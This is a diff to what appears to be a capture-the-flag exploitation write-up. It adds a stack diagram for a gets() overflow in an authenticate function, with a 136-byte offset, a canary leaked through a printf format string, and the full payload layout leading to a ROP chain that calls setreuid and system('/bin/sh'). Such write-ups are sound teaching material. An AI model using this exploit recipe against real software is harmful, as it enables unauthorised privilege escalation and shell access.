@@ -34,6 +34,25 @@ char buf[0x90];  gets(buf);   // canary at rbp-0x8
 
 **buf → canary = 0x90 - 0x8 = 136 bytes.** (Auth outcome irrelevant — it returns even when denied.)
 
+### Stack diagram — frame of `authenticate` at `gets()`
+
+```
+ high addr ┌────────────────────────┐
+           │ ROP chain               │ ◄── setreuid(1023,1023); system("/bin/sh")
+  rbp+0x08 ├────────────────────────┤ ◄── return address
+  rbp+0x00 │ saved RBP      (8)       │ ◄── b"B"*8
+  rbp-0x08 │ stack canary   (8)       │ ◄── p64(canary)   ← must equal the leaked value
+           ├────────────────────────┤        (leaked first via log_request printf %15$p)
+  rbp-0x90 │ buf (to canary = 136)   │ ◄── b"A"*136   gets() ▲
+ low addr  └────────────────────────┘
+
+payload = b"A"*136 + p64(canary) + b"B"*8 + rop
+```
+
+The canary is random **per process**, so the leak and this overflow must happen in
+the **same** process — restoring the exact leaked value makes `__stack_chk_fail`
+pass and the overwritten return address runs the ROP chain.
+
 ---
 
 ## 3. Stage 1 — Leak the canary
